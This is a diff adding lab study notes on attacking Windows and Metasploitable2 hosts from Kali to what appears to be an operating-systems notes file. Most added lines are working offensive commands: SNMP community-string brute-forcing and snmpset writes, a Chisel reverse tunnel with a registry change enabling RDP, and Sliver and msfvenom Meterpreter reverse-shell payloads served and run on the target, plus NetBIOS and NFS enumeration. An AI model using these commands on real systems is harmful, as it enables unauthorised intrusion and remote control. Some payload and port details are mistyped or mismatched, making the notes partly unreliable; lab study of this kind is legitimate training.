@@ -236,3 +236,40 @@ Functions of HAL:(Hardware Abstraction Layer (HAL) is a component of Windows tha
 - System Compatibility
 
 
+
+
+```
+SNMP
+Win7 Control Panel>On WMI SNMP provider under SNMP, run(services.msc)>add community strings public,private
+Kali nmap -sV -p161-162 -sU <windows_IP>
+nmap --script=snmp-brute.nse <Windows_IP> -p161 -sU 
+snmpcheck -c private <windows_IP>
+snmpset -v1 -c private <windows_IP> 1.3.6.1.2.1.1.5.0 s "r2" 
+msfconsole>search snmp login> use 4> set RHOSTS <windows_IP>> set PASSWORD public> run
+```
+
+```
+HTTP Tunneling
+Install Chisel on Kali, Windows
+kali:chisel server -p 9090 --reverse
+windows:.\chisel.exe client <Kali_IP>:9090 R:3389:127.0.0.1:3389
+Set-ItemProperty -Path "HKLM:\System\CurrentControlSet\Control\Terminal Server" -Name "fDenyTSConnections" -Value 0
+Kali:sudo apt install remmina
+Add new connection profile on Remmina and connect.
+```
+
+```
+Custom Payload
+apt install sliver, sliver-server, mtls --lhost <kali_IP> --lport 7575, generate --mtls 192.168.231.159:7575 --os windows --arch amd64 --name virus --save /home/kali/Desktop, python3 -m http.server, download and run on windows, use <ID> to get shell
+Using msfvenom -p windows/64x/meterpreter/reverse_tcp LHOST=<Kali_IP> LPORT=443 -f exe -o name.exe, download on windows, on kali use exploit/multi/handler, set payload windows/64x/meterpreter/reverse_tcp, set LHOST<KALIIP>, set LPORT 4444, run
+```
+
+```
+NetBIOS Enumeration(Kali, Metasploitable2)
+nmblookup -A <metasploitable_IP>
+nbtscan <metasploitable_IP> <CIDR Value>
+NFS Enumeration
+nmap -sV -p111,2049 <target_IP>
+ls -l /usr/share/nmap/scripts | grep nfs
+```
+
